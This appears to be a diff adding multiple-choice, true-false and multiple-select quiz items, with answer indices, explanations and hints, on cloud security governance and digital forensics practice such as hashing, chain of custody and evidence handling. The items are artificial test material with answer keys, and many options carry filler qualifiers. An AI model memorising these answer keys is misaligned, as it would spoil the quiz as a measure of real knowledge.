+    q: "Which issue is central to data sovereignty?",
+    options: ["Which country's laws and authorities can reach the data","The colour of the management console, in most organisations","The brand of server used in the data centre, as a rule","The CPU model of the virtual machines, in most cases"],
+    correct: 0, why: "Jurisdiction. Correct: which country's laws.",
+    hint: "Law."
+  },
+  {
+    id: 3919, rank: 4, role: "cloud-security", topic: "Zone Failure Reading", difficulty: "EXPERT",
+    exhibit: "Service: payments-api\nInstances: 3\nAvailability zones used: 1 (eu-west-1a)",
+    q: "What does this summary reveal?",
+    options: ["Auto-recovery that has been proven in an exercise, as is common in many organisations","A single availability zone dependency creating a single point of failure, as a rule","Strong multi-zone resilience across the region, as is common in many organisations","A backup region that has been tested recently, under typical conditions in practice"],
+    correct: 1, why: "One zone. Match each option to the facts.",
+    hint: "Zones."
+  },
+  {
+    id: 3920, rank: 4, role: "cloud-security", topic: "Confidential Computing (Tricky)", difficulty: "EXPERT",
+    q: "What does confidential computing add?",
+    options: ["Disk encryption for stored data and nothing more, under typical conditions","Backup scheduling for the virtual machines","Hardware-based protection of data while it is being processed, in most cases","Network firewalling at the edge of the environment, as a general rule"],
+    correct: 2, why: "In use. Correct: hardware-based protection of data.",
+    hint: "Hardware."
+  },
+  {
+    id: 3921, rank: 4, role: "cloud-security", topic: "Provider Report Use", difficulty: "EXPERT",
+    q: "How should a provider assurance report be used?",
+    options: ["Assume it covers your own configuration choices, although exceptions can occur","Never read it because it is only for auditors, under typical conditions in practice","Ignore its listed exceptions as unimportant","Check its scope and period and map controls to your own responsibilities, in practice"],
+    correct: 3, why: "Limits. Correct: check its scope and period.",
+    hint: "Scope."
+  },
+  {
+    id: 3922, rank: 4, role: "cloud-security", topic: "Preventive Versus Detective", difficulty: "EXPERT",
+    q: "Which pair is correct?",
+    options: ["Preventive guardrails stop risky actions, while detective guardrails alert after the fact","Guardrails are unnecessary in a well-run cloud","Detective guardrails block actions before they happen, as is common in many organisations","Preventive guardrails only raise alerts after the fact, as is common in many organisations"],
+    correct: 0, why: "Both. Correct: preventive guardrails stop risky actions.",
+    hint: "Prevent."
+  },
+  {
+    id: 3923, rank: 4, role: "cloud-security", topic: "BYOK Meaning", difficulty: "EXPERT",
+    q: "What does bring your own key mean?",
+    options: ["Keys are not used in the service, under typical conditions in practice","Keys are published for anyone to use, under typical conditions in practice","The provider supplies and controls all keys, as is common in many organisations","The customer supplies or controls key material used by the provider service"],
+    correct: 3, why: "Key control. Match each option to the facts.",
+    hint: "Key."
+  },
+  {
+    id: 3924, rank: 4, role: "cloud-security", type: "true-false", topic: "Exit Testing", difficulty: "EXPERT",
+    q: "An untested exit plan is a weak control.",
+    options: ["False","True"],
+    correct: 1, why: "Test it. So the statement is true.",
+    hint: "Test."
+  },
+  {
+    id: 3925, rank: 4, role: "cloud-security", type: "true-false", topic: "Single Provider Risk", difficulty: "EXPERT",
+    q: "Heavy dependence on one provider can be a concentration risk.",
+    options: ["False","True"],
+    correct: 1, why: "Concentration. So the statement is true.",
+    hint: "Dependence."
+  },
+  {
+    id: 3926, rank: 4, role: "cloud-security", type: "true-false", topic: "Cost Security Trade", difficulty: "EXPERT",
+    q: "Disabling logging is a good way to cut cloud costs safely.",
+    options: ["False","True"],
+    correct: 0, why: "Logs support detection. So the statement is false.",
+    hint: "Keep logs."
+  },
+  {
+    id: 3927, rank: 4, role: "cloud-security", topic: "Provider Loss Exercise", difficulty: "EXPERT",
+    q: "What best shows that a critical service can survive loss of its main cloud provider?",
+    options: ["A contract clause stating that the provider is highly reliable","A tested recovery or portability exercise with measured results","A statement from the provider that outages are rare, as a rule","An architecture diagram showing a second region, in most cases"],
+    correct: 1, why: "Proof comes from testing. Correct: a tested recovery or portability exercise.",
+    hint: "Test it."
+  },
+  {
+    id: 3928, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Sovereignty Controls", difficulty: "EXPERT",
+    q: "Which TWO controls support data sovereignty requirements?",
+    options: ["Unlimited administrator access from any country, as a rule","Allowing any engineer to export data, as a general rule","Key custody inside the required jurisdiction","Operational access limited to approved personnel","Storing keys with the provider outside the jurisdiction"],
+    correct: [2, 3], why: "Control location and access. Correct: key custody inside the required jurisdiction.",
+    hint: "Keys."
+  },
+  {
+    id: 3929, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Governance Operating Model", difficulty: "EXPERT",
+    q: "Which TWO features show an effective cloud governance operating model?",
+    options: ["No inventory of accounts, as a general rule","Accounts created informally by any team","Guardrails enforced as code","Policies enforced only by annual review","A named owner for every account, as a rule"],
+    correct: [2, 4], why: "Ownership and automation. Correct includes: guardrails enforced as code.",
+    hint: "Owner."
+  },
+  {
+    id: 3930, rank: 4, role: "cloud-security", type: "multiple-select", topic: "Verification In Zero Trust", difficulty: "EXPERT",
+    q: "Which TWO describe verification in a zero trust cloud design?",
+    options: ["Access limited to specific applications, as a rule","Continuous evaluation of device and identity signals, as a rule","One check at sign-in then full network access","Trust based on source address alone, under typical conditions","Shared service credentials, in most cases and in normal conditions"],
+    correct: [0, 1], why: "Continuous and narrow. Correct includes: continuous evaluation of device.",
+    hint: "Continuous."
+  },
+  {
+    id: 3931, rank: 0, role: "digital-forensics", topic: "Matching Hashes Meaning", difficulty: "BEGINNER",
+    exhibit: "Source SHA-256: 9f2c...a41e\nImage SHA-256: 9f2c...a41e",
+    q: "The hash of a forensic image matches the hash of the source drive. What does this establish?",
+    options: ["The owner of the drive has been identified, as is common in many organisations","The drive contains no malware of any kind","The image is an exact copy of the source at the time of imaging, as a rule","The drive was never tampered with before it was seized, as a general rule"],
+    correct: 2, why: "Matching hashes show identical content, not innocence or origin.",
+    hint: "Identical copy."
+  },
+  {
+    id: 3932, rank: 0, role: "digital-forensics", topic: "Power Off Decision", difficulty: "BEGINNER",
+    q: "An examiner must decide whether to power off a running suspect computer. What is the main cost of powering off?",
+    options: ["Volatile data such as RAM contents is lost","The case becomes inadmissible automatically","The disk is permanently erased by the shutdown","The hash values of the files all change, as a rule"],
+    correct: 0, why: "RAM is lost without power. Correct: volatile data such as RAM contents is lost.",
+    hint: "Volatile."
+  },
+  {
+    id: 3933, rank: 0, role: "digital-forensics", topic: "Write Blocker Purpose (Tricky)", difficulty: "BEGINNER",
+    q: "What does a hardware write blocker do?",
+    options: ["Allows reading a drive while preventing any writes to it","Deletes unused files from the source drive, in practice","Encrypts the drive while it is being imaged, in most cases","Speeds up the imaging process considerably, as a rule"],
+    correct: 0, why: "Protect source. Correct: allows reading a drive.",
+    hint: "Read only."
+  },
+  {
+    id: 3934, rank: 0, role: "digital-forensics", topic: "Original Evidence Handling", difficulty: "BEGINNER",
+    q: "Why do examiners analyse a forensic copy rather than the original?",
+    options: ["Originals have no evidential value once copied, in practice","Copies prove who owned the original device, as a general rule","To preserve the original unchanged and allow repeat analysis, as a rule","Copies are always faster to read than originals, as a rule"],
+    correct: 2, why: "Preserve. Correct: to preserve the original unchanged.",
+    hint: "Copy."
+  },
+  {
+    id: 3935, rank: 0, role: "digital-forensics", topic: "Timestamp Offset", difficulty: "BEGINNER",
+    exhibit: "Device clock: 2025-03-02 09:00 UTC\nReference time: 2025-03-02 11:30 UTC\nOffset note: none",
+    q: "A device clock was 2.5 hours behind the reference time when seized. What must the examiner do?",
+    options: ["Delete the timestamps that look wrong","Ignore it since clocks are never exact, although exceptions can occur","Reset the clock before imaging to correct it, under typical conditions","Record the offset and correct event times in the timeline, in most cases"],
+    correct: 3, why: "Document skew. Match each option to the facts.",
+    hint: "Offset."
+  },
+  {
+    id: 3936, rank: 0, role: "digital-forensics", topic: "Custody Record Content", difficulty: "BEGINNER",
+    q: "Which detail belongs in a chain of custody form?",
+    options: ["The cost of running the case to date, as a rule","Who handled the item, when, and for what purpose","The room temperature where the item was stored","The suspect's favourite music and hobbies, as a rule"],
+    correct: 1, why: "Custody. Correct: who handled the item.",
+    hint: "Who and when."
+  },
+  {
+    id: 3937, rank: 0, role: "digital-forensics", topic: "Metadata Value", difficulty: "BEGINNER",
+    q: "Which information can file metadata commonly provide?",
+    options: ["The owner's bank balance at the time","The device PIN used to unlock the screen, under typical conditions in practice","The user's account password in clear text, as is common in many organisations","Creation and modification times and sometimes the authoring software, as a rule"],
+    correct: 3, why: "Metadata. Correct: creation and modification times.",
+    hint: "Times."
+  },
+  {
+    id: 3938, rank: 0, role: "digital-forensics", topic: "Contemporaneous Notes (Tricky)", difficulty: "BEGINNER",
+    q: "Why should examination notes be written at the time of the work?",
+    options: ["They remove the need for hash values, as is common in many organisations","They are more accurate and credible than notes recalled later, in practice","They avoid any review by a second examiner, although exceptions can occur","They are shorter and so quicker to read later"],
+    correct: 1, why: "Credibility. Correct: they are more accurate.",
+    hint: "Now."
+  },
+  {
+    id: 3939, rank: 0, role: "digital-forensics", type: "true-false", topic: "Hash Meaning", difficulty: "BEGINNER",
+    q: "Matching hashes of source and image show the image is an exact copy.",
+    options: ["False","True"],
+    correct: 1, why: "Integrity. So the statement is true.",
+    hint: "Match."
+  },
+  {
+    id: 3940, rank: 0, role: "digital-forensics", type: "true-false", topic: "Metadata Timestamps", difficulty: "BEGINNER",
+    q: "File metadata can include creation and modification times.",
+    options: ["False","True"],
+    correct: 1, why: "Timelines. So the statement is true.",
+    hint: "Times."
+  },
+  {
+    id: 3941, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Evidence Labelling", difficulty: "BEGINNER",
+    q: "Which TWO practices support good evidence labelling?",
+    options: ["Skipping photographs to save time, in practice","A photograph taken before packaging, in practice","Reusing identifiers between cases, as a rule","Labels written in pencil on the outer bag only","A unique identifier on each item, as a rule"],
+    correct: [1, 4], why: "Label and record. Correct includes: a photograph taken before packaging.",
+    hint: "Identifier."
+  },
+  {
+    id: 3942, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Imaging Prerequisites", difficulty: "BEGINNER",
+    q: "Which TWO items should be in place before imaging a drive?",
+    options: ["Skipping hash calculation, as a general rule","Leaving the source writable, as a general rule","Verified clean destination storage, in most cases","Reusing destination media without wiping","Write protection on the source"],
+    correct: [2, 4], why: "Protect source and avoid contamination. Correct includes: verified clean destination storage.",
+    hint: "Write protect."
+  },
+  {
+    id: 3943, rank: 0, role: "digital-forensics", type: "multiple-select", topic: "Time Evidence Basics", difficulty: "BEGINNER",
+    q: "Which TWO practices handle time evidence correctly?",
+    options: ["Record the device clock offset","State the time zone used in the report, as a rule","Assume all devices share the same clock, as a rule","Correct the clock before imaging, in practice","Report times without a zone"],
+    correct: [0, 1], why: "Time needs context. Correct includes: record the device clock offset.",
+    hint: "Offset."
+  },
+  {
+    id: 3944, rank: 0, role: "digital-forensics", type: "true-false", topic: "Editing Originals", difficulty: "BEGINNER",
+    q: "Examiners may edit original evidence if they record the changes.",
+    options: ["False","True"],
+    correct: 0, why: "Originals should not be altered. So the statement is false.",
+    hint: "Never."
+  },
+  {
+    id: 3945, rank: 1, role: "digital-forensics", topic: "Order of Volatility (Tricky)", difficulty: "INTERMEDIATE",
+    q: "Which item should be collected first from a live system?",
+    options: ["The installed software list taken from a backup","Printed documents found on the desk, as a general rule","Memory contents, because they are the most volatile","The archived backup tapes stored in a safe, as a rule"],
+    correct: 2, why: "Most volatile first. Match each option to the facts.",
+    hint: "RAM."
+  },
+  {
+    id: 3946, rank: 1, role: "digital-forensics", topic: "Deleted File Reality", difficulty: "INTERMEDIATE",
+    q: "A user deletes a file and empties the recycle bin. What is usually true?",
+    options: ["The content may remain on disk until it is overwritten, as a rule","It is immediately wiped from the platters in every case","The hashes of all other files change at once, as a rule","It cannot be recovered under any circumstances"],
+    correct: 0, why: "Remnants. Match each option to the facts.",
+    hint: "Not gone."
+  },
+  {
+    id: 3947, rank: 1, role: "digital-forensics", topic: "Time Zone Handling", difficulty: "INTERMEDIATE",
+    q: "Two sources record the same event as 14:05 local (UTC+2) and 12:05 UTC. What is correct?",
+    options: ["They are the same moment once converted to a common time","One of the two sources must be wrong","They are unrelated events that happened separately","They are two hours apart in reality, in many situations"],
+    correct: 0, why: "Normalise. Correct: they are the same moment once converted.",
+    hint: "UTC."
+  },
+  {
+    id: 3948, rank: 1, role: "digital-forensics", topic: "Authority Check", difficulty: "INTERMEDIATE",
+    q: "What should an examiner confirm before examining a seized device?",
+    options: ["The brand of the device being examined, although exceptions can occur","Legal authority to search and the scope of what may be examined, as a rule","The examiner's holiday dates and availability, as is common in many organisations","The colour of the device's case, under typical conditions in practice"],
+    correct: 1, why: "Authority. Correct: legal authority to search.",
+    hint: "Authority."
+  },
+  {
+    id: 3949, rank: 1, role: "digital-forensics", topic: "Log Retention Impact", difficulty: "INTERMEDIATE",
+    q: "Why does short log retention matter in an investigation?",
+    options: ["It removes the need for any evidence, under typical conditions in practice","It improves the use of storage space, under typical conditions in practice","It speeds up analysis by reducing the data, although exceptions can occur","Older activity may be unavailable, leaving the timeline incomplete, as a rule"],
+    correct: 3, why: "Retention. Correct: older activity may be unavailable.",
+    hint: "Missing."
+  },
+  {
+    id: 3950, rank: 1, role: "digital-forensics", topic: "File System Terms", difficulty: "INTERMEDIATE",
+    q: "In NTFS, what is the Master File Table?",
+    options: ["A backup schedule for the volume, in most environments","A list of passwords held by the system, as a general rule","A structure recording metadata for files on the volume","A network routing table used by switches, in practice"],
+    correct: 2, why: "MFT. Match each option to the facts.",
+    hint: "Metadata."
+  },
+  {
+    id: 3951, rank: 1, role: "digital-forensics", topic: "Packet Capture Use", difficulty: "INTERMEDIATE",
+    q: "What can packet capture help reconstruct?",
+    options: ["The user's passwords at rest on the device, as a rule","Network conversations and suspicious destinations","Screen contents displayed to the user","Deleted emails stored on a local disk, as a rule"],
+    correct: 1, why: "Network evidence. Correct: network conversations and suspicious destinations.",
+    hint: "Packets."
+  },
+  {
+    id: 3952, rank: 1, role: "digital-forensics", type: "true-false", topic: "Live Analysis Safe", difficulty: "INTERMEDIATE",
+    q: "Running tools on a live system never changes its state.",
+    options: ["False","True"],
+    correct: 0, why: "Actions alter state. So the statement is false.",
+    hint: "Alters."
+  },
+  {
+    id: 3953, rank: 1, role: "digital-forensics", topic: "Live Server Collection", difficulty: "INTERMEDIATE",
+    q: "An analyst must collect data from a live server. Which approach best limits changes?",
+    options: ["Run trusted tools from external media and document every command and its output, as a rule","Run commands from the user's account without notes, under typical conditions in practice","Reboot the server into a clean state first","Install forensic software on the server's system disk first, as is common in many organisations"],
+    correct: 0, why: "Minimise and document. Correct: run trusted tools from external media.",
+    hint: "Trusted tools."
+  },
+  {
+    id: 3954, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Mobile Triage Points", difficulty: "INTERMEDIATE",
+    q: "Which TWO steps suit early handling of a seized phone?",
+    options: ["Place it in airplane mode or a shielded container, as a rule","Connect it to the office Wi-Fi, although exceptions can occur","Record its power state and screen state","Power-cycle it to refresh it, although exceptions can occur","Let the owner change the passcode, under typical conditions"],
+    correct: [0, 2], why: "Prevent remote changes. Match each option to the facts.",
+    hint: "Isolate."
+  },
+  {
+    id: 3955, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Hash Practice", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices make hash use reliable?",
+    options: ["Record the algorithm and value at acquisition","Use unrecorded algorithms, in most cases","Skip verification for copies, in many situations","Re-verify hashes at later stages","Compute hashes only after analysis"],
+    correct: [0, 3], why: "Integrity checking. Correct includes: re-verify hashes at later stages.",
+    hint: "Record."
+  },
+  {
+    id: 3956, rank: 1, role: "digital-forensics", type: "multiple-select", topic: "Log Source Priorities", difficulty: "INTERMEDIATE",
+    q: "Which TWO log sources are usually high value early in an intrusion case?",
+    options: ["Badge logs for the car park, as a rule","Firewall and proxy logs, as a general rule","Calendar entries, in most cases","Authentication logs, as a rule","Printer logs"],
+    correct: [1, 3], why: "Access and network evidence. Correct includes: firewall and proxy logs.",
+    hint: "Auth."
+  },
+  {
+    id: 3957, rank: 1, role: "digital-forensics", type: "true-false", topic: "One Bit Change", difficulty: "INTERMEDIATE",
+    q: "Hash values stay the same if a single bit in a file changes.",
+    options: ["False","True"],
+    correct: 0, why: "Any change alters the hash. So the statement is false.",
+    hint: "Sensitive."
+  },
+  {
+    id: 3958, rank: 1, role: "digital-forensics", type: "true-false", topic: "Unallocated Remnants", difficulty: "INTERMEDIATE",
+    q: "Unallocated space can contain remnants of previously deleted files.",
+    options: ["False","True"],
+    correct: 1, why: "Deleted data may remain until overwritten. So the statement is true.",
+    hint: "Remnants."
+  },
+  {
+    id: 3959, rank: 2, role: "digital-forensics", topic: "Prefetch Meaning", difficulty: "ADVANCED",
+    q: "What can a Windows Prefetch file indicate?",
+    options: ["The user's password stored in plain text, under typical conditions","A copy of all the emails the user sent, although exceptions can occur","That a program was executed, with run times and counts, as a rule","The user's browsing history across all sites, as a general rule"],
+    correct: 2, why: "Execution. Correct: that a program was executed.",
+    hint: "Run."
+  },
+  {
+    id: 3960, rank: 2, role: "digital-forensics", topic: "Mount Safely", difficulty: "ADVANCED",
+    q: "What is the safest way to mount an evidence image for analysis?",
+    options: ["Without any hash verification to save time","As a network share that everyone can open","Read-write so that the examiner can add notes","Read-only, verifying hashes before and after"],
+    correct: 3, why: "Protect. Correct: read-only, verifying hashes before and after.",
+    hint: "Read only."
+  },
+  {
+    id: 3961, rank: 2, role: "digital-forensics", topic: "Timeline Mixed Zones", difficulty: "ADVANCED",
+    exhibit: "Source A logs: local time (UTC+2)\nSource B logs: UTC\nEvent seen at 14:05 (A) and 12:05 (B)",
+    q: "Source A logs local time (UTC+2) and Source B logs UTC. What is the best practice?",
+    options: ["Use source B as it is and ignore the other, under typical conditions in practice","Use source A as it is and ignore the other, as is common in many organisations","Ignore time zones because the dates match","Convert both to a common time such as UTC before building a timeline, as a rule"],
+    correct: 3, why: "Normalise. Correct: convert both to a common time such as UTC.",
+    hint: "UTC."
+  },
+  {
+    id: 3962, rank: 2, role: "digital-forensics", topic: "Anti-forensics Evidence", difficulty: "ADVANCED",
+    q: "What may cleared event logs indicate?",
+    options: ["A faster computer after a clean installation, although exceptions can occur","Possible anti-forensic activity and an attempt to hide traces, as a rule","Normal operating system updates being installed, in many situations","A successful backup completed overnight, although exceptions can occur"],
+    correct: 1, why: "Hiding. Correct: possible anti-forensic activity.",
+    hint: "Cleared."
+  },
+  {
+    id: 3963, rank: 2, role: "digital-forensics", topic: "Known Good Hashes", difficulty: "ADVANCED",
+    q: "What is the main use of known-good hash sets?",
+    options: ["Filtering out standard system files to reduce review effort, as a rule","Proving the guilt of the suspect, as is common in many organisations","Decrypting files that are encrypted","Finding new malware without further analysis, although exceptions can occur"],
+    correct: 0, why: "Filtering. Correct: filtering out standard system files.",
+    hint: "Known."
+  },
+  {
+    id: 3964, rank: 2, role: "digital-forensics", topic: "Alternate Data Streams (Tricky)", difficulty: "ADVANCED",
+    q: "What are NTFS alternate data streams?",
+    options: ["Email attachments held in a mailbox, under typical conditions in practice","Network packets captured on the wire, under typical conditions in practice","Additional data attached to a file that basic listings may not show, as a rule","Encrypted volumes stored on the disk, under typical conditions in practice"],
+    correct: 2, why: "Hidden data. Correct: additional data attached.",
+    hint: "Streams."
+  },
+  {
+    id: 3965, rank: 2, role: "digital-forensics", topic: "Memory Image Value", difficulty: "ADVANCED",
+    q: "What can a memory image reveal that a disk image may not?",
+    options: ["Running processes and network connections at the time of capture","Printer toner levels, in most cases and in normal conditions","Office locations of the staff involved, in most environments","Deleted paper files from the office, as is common in many organisations"],
+    correct: 0, why: "Live state. Match each option to the facts.",
+    hint: "Processes."
+  },
+  {
+    id: 3966, rank: 2, role: "digital-forensics", topic: "Shadow Copy Use", difficulty: "ADVANCED",
+    q: "What is a forensic use of volume shadow copies?",
+    options: ["Deleting logs to save storage, under typical conditions in practice","Proving that malware was installed","Encrypting volumes after imaging, under typical conditions in practice","Finding earlier versions of files and comparing system state over time, as a rule"],
+    correct: 3, why: "Snapshots. Correct: finding earlier versions of files.",
+    hint: "Versions."
+  },
+  {
+    id: 3967, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Forensic Toolkit Facts", difficulty: "ADVANCED",
+    q: "Which TWO statements about The Sleuth Kit are correct?",
+    options: ["It sends email, as is common in many organisations","It shares printers, under typical conditions","It analyses file systems","It can help recover deleted entries, as a general rule","It repairs hardware, although exceptions can occur"],
+    correct: [2, 3], why: "Tool. Correct includes: it analyses file systems.",
+    hint: "File system."
+  },
+  {
+    id: 3968, rank: 2, role: "digital-forensics", type: "true-false", topic: "Registry Scope", difficulty: "ADVANCED",
+    q: "The Windows registry stores only hardware settings.",
+    options: ["False","True"],
+    correct: 0, why: "It holds config and activity traces. So the statement is false.",
+    hint: "More."
+  },
+  {
+    id: 3969, rank: 2, role: "digital-forensics", type: "true-false", topic: "Hash Set Filtering", difficulty: "ADVANCED",
+    q: "Known-good hash sets can reduce the number of files to review.",
+    options: ["False","True"],
+    correct: 1, why: "Filter. So the statement is true.",
+    hint: "Filter."
+  },
+  {
+    id: 3970, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Cloud Account Evidence", difficulty: "ADVANCED",
+    q: "Which TWO items matter for cloud account evidence?",
+    options: ["The number of browser tabs, in practice","Identity provider logs","Provider retention settings, as a rule","The colour of the console theme, as a rule","The employee's desk location"],
+    correct: [1, 2], why: "Know retention and identity. Correct includes: identity provider logs.",
+    hint: "Retention."
+  },
+  {
+    id: 3971, rank: 2, role: "digital-forensics", type: "multiple-select", topic: "Registry Hive Scope", difficulty: "ADVANCED",
+    q: "Which TWO statements about Windows registry hives are correct?",
+    options: ["System hives hold machine configuration","Hives hold only deleted files, under typical conditions","All hives contain only hardware voltages, as a rule","User hives hold network packets, in many situations","User-specific hives hold per-user settings, as a rule"],
+    correct: [0, 4], why: "Different hives, different scope.",
+    hint: "Scope."
+  },
+  {
+    id: 3972, rank: 2, role: "digital-forensics", type: "true-false", topic: "Read Only Mount Hash", difficulty: "ADVANCED",
+    q: "Examining a read-only mounted image does not change the image's hash.",
+    options: ["False","True"],
+    correct: 1, why: "No writes occur. So the statement is true.",
+    hint: "Read only."
+  },
+  {
+    id: 3973, rank: 3, role: "digital-forensics", topic: "Cloud Evidence Challenge", difficulty: "EXPERT",
+    q: "Which factor most complicates cloud evidence collection?",
+    options: ["No jurisdiction issues arising at all","Dependence on provider cooperation and log retention limits","Unlimited retention of every log","Direct access to every physical disk, under typical conditions"],
+    correct: 1, why: "Cloud. Correct: dependence on provider cooperation.",
+    hint: "Provider."
+  },
+  {
+    id: 3974, rank: 3, role: "digital-forensics", topic: "Mobile Isolation Reason", difficulty: "EXPERT",
+    q: "Why isolate a seized phone from networks?",
+    options: ["To allow the owner to keep control of the device, as a rule","To speed up applications on the phone, under typical conditions","To prevent remote wipe and stop new data overwriting evidence","To improve battery life during analysis, as a general rule"],
+    correct: 2, why: "Isolate. Correct: to prevent remote wipe.",
+    hint: "Wipe."
+  },
+  {
+    id: 3975, rank: 3, role: "digital-forensics", topic: "Fact Versus Opinion", difficulty: "EXPERT",
+    q: "How should a credible report treat facts and opinions?",
+    options: ["Separate observed facts from opinions and state limitations, as a rule","Overstate conclusions to help the instructing party, as a rule","Blend them together so the report reads smoothly, as a rule","Hide uncertainty so the report sounds confident, as a rule"],
+    correct: 0, why: "Clarity. Correct: separate observed facts from opinions.",
+    hint: "Separate."
+  },
+  {
+    id: 3976, rank: 3, role: "digital-forensics", topic: "Reproducibility (Tricky)", difficulty: "EXPERT",
+    q: "What supports reproducible forensic findings?",
+    options: ["Undocumented steps that only the examiner remembers","Documented methods and preserved original evidence","Overwritten data that cannot be checked again","Unverified tools used without any testing, as a rule"],
+    correct: 1, why: "Repeatable. Correct: documented methods and preserved original evidence.",
+    hint: "Methods."
+  },
+  {
+    id: 3977, rank: 3, role: "digital-forensics", topic: "Encrypted Device", difficulty: "EXPERT",
+    exhibit: "Seized laptop: full-disk encryption enabled\nSystem found powered on and unlocked",
+    q: "A laptop with full-disk encryption is found running and unlocked. What is key?",
+    options: ["Waiting for the owner to return and unlock it, although exceptions can occur","Ignoring the encryption and imaging only the disk, in most environments","Powering it off at once to preserve the state","Capturing data while it is accessible, following legal authority, as a rule"],
+    correct: 3, why: "Live state. Correct: capturing data while it is accessible.",
+    hint: "Unlocked."
+  },
+  {
+    id: 3978, rank: 3, role: "digital-forensics", topic: "Cognitive Bias", difficulty: "EXPERT",
+    q: "Which practice best reduces examiner bias?",
+    options: ["Deciding early on a theory and stopping the search, as a general rule","Avoiding any review by a colleague, as is common in many organisations","Considering alternative explanations and using peer review, as a rule","Ignoring any data that contradicts the theory"],
+    correct: 2, why: "Bias. Correct: considering alternative explanations.",
+    hint: "Peer."
+  },
+  {
+    id: 3979, rank: 3, role: "digital-forensics", topic: "Triage Versus Imaging", difficulty: "EXPERT",
+    q: "How do triage and full imaging differ?",
+    options: ["Triage is faster but less complete, while full imaging preserves more evidence","They are identical in speed and in completeness","Imaging is always faster than a triage collection, although exceptions can occur","Triage preserves everything that full imaging does, although exceptions can occur"],
+    correct: 0, why: "Trade-off. Correct: triage is faster but less complete.",
+    hint: "Speed."
+  },
+  {
+    id: 3980, rank: 3, role: "digital-forensics", topic: "Scope Limits", difficulty: "EXPERT",
+    q: "How should review be limited?",
+    options: ["Ignoring privacy concerns for the people involved, under typical conditions","Reviewing everything on the device found","To the authorised scope, using agreed search terms and recorded exclusions","Copying data beyond the authorised scope, although exceptions can occur"],
+    correct: 2, why: "Scope. Correct: to the authorised scope.",
+    hint: "Authorised."
+  },
+  {
+    id: 3981, rank: 3, role: "digital-forensics", type: "true-false", topic: "Encrypted Storage", difficulty: "EXPERT",
+    q: "Encrypted storage can never be examined in any circumstance.",
+    options: ["False","True"],
+    correct: 0, why: "Keys or live access may allow it. So the statement is false.",
+    hint: "Not always."
+  },
+  {
+    id: 3982, rank: 3, role: "digital-forensics", type: "true-false", topic: "Anchoring Bias (Tricky)", difficulty: "EXPERT",
+    q: "Early assumptions can bias an examiner if alternatives are ignored.",
+    options: ["False","True"],
+    correct: 1, why: "Consider alternatives. So the statement is true.",
+    hint: "Bias."
+  },
+  {
+    id: 3983, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Legal Request Handling", difficulty: "EXPERT",
+    q: "Which TWO steps suit handling a legal request for data?",
+    options: ["Skip verification for urgent requests","Provide everything held to be safe","Share with all staff first, as a rule","Limit disclosure to what is requested, as a rule","Verify the authority of the request"],
+    correct: [3, 4], why: "Authority and proportion. Correct includes: limit disclosure to what is requested.",
+    hint: "Verify."
+  },
+  {
+    id: 3984, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Report Review Controls", difficulty: "EXPERT",
+    q: "Which TWO controls improve forensic report quality?",
+    options: ["Skipping review for small cases, as a rule","Removing uncertainty from the text","Checks that figures match the evidence, as a rule","Review by the author only, as a rule","Peer review of conclusions, as a rule"],
+    correct: [2, 4], why: "Quality assurance. Correct includes: checks that figures match the evidence.",
+    hint: "Peer."
+  },
+  {
+    id: 3985, rank: 3, role: "digital-forensics", type: "multiple-select", topic: "Retention Planning", difficulty: "EXPERT",
+    q: "Which TWO belong in evidence retention planning?",
+    options: ["Retention periods agreed with the client","Keep evidence indefinitely by default, as a rule","Dispose without a record, as a general rule","Secure storage and logged disposal, as a rule","Store on personal devices, as a general rule"],
+    correct: [0, 3], why: "Plan the lifecycle. Correct includes: secure storage and logged disposal.",
+    hint: "Agreed."
+  },
+  {
+    id: 3986, rank: 3, role: "digital-forensics", type: "true-false", topic: "Report Limitations", difficulty: "EXPERT",
+    q: "A forensic report should state its limitations and assumptions.",
+    options: ["False","True"],
+    correct: 1, why: "Honest limits aid reviewers. So the statement is true.",
+    hint: "State limits."
+  },
+  {
+    id: 3987, rank: 4, role: "digital-forensics", topic: "Admissibility Issue", difficulty: "EXPERT",
+    q: "Which weakness most threatens admissibility of digital evidence?",
+    options: ["The font used in the final report, in most cases and in normal conditions","The colour of the case file","The examiner's accent or manner of speaking","Gaps in chain of custody and poor documentation of methods, as a rule"],
+    correct: 3, why: "Reliability. Correct: gaps in chain of custody.",
+    hint: "Custody."
+  },
+  {
+    id: 3988, rank: 4, role: "digital-forensics", topic: "Cross Border Data", difficulty: "EXPERT",
+    q: "What must be considered when evidence is stored in another country?",
+    options: ["The decor of the offices of the provider, under typical conditions in practice","Legal restrictions on access and transfer and mutual assistance routes, as a rule","The local weather where the data centre is","The colour of the servers that hold the data, as is common in many organisations"],
+    correct: 1, why: "Law. Correct: legal restrictions on access.",
+    hint: "Jurisdiction."
+  },
+  {
+    id: 3989, rank: 4, role: "digital-forensics", topic: "Privilege Preservation", difficulty: "EXPERT",
+    q: "How can privilege be better preserved in an investigation?",
+    options: ["Skip legal involvement to save cost and time, although exceptions can occur","Direct the investigation through counsel and limit distribution of reports","Share findings widely across the organisation, under typical conditions","Publish the results on the intranet, in most cases and in normal conditions"],
+    correct: 1, why: "Privilege. Correct: direct the investigation through counsel.",
+    hint: "Counsel."
+  },
+  {
+    id: 3990, rank: 4, role: "digital-forensics", topic: "Expert Duty", difficulty: "EXPERT",
+    q: "What is an expert witness's primary duty?",
+    options: ["To overstate certainty so the court is persuaded, in most cases","To avoid disclosing the limits of the opinion, in many situations","To be objective and independent of the instructing party, as a rule","To support whoever is paying for the report, in most organisations"],
+    correct: 2, why: "Independence. Match each option to the facts.",
+    hint: "Objective."
+  },
+  {
+    id: 3991, rank: 4, role: "digital-forensics", topic: "Data Volume Response", difficulty: "EXPERT",
+    exhibit: "Seized: 40 TB across 22 devices\nTime available: 5 days",
+    q: "With 40 TB across 22 devices and 5 days, what approach is best?",
+    options: ["Review everything manually however long it takes, as a rule","Ignore the time limits set by the instructing party, as a rule","Assume that more data always means better results","Prioritise by relevance and agree scope and search strategy, as a rule"],
+    correct: 3, why: "Pragmatic. Correct: prioritise by relevance.",
+    hint: "Prioritise."
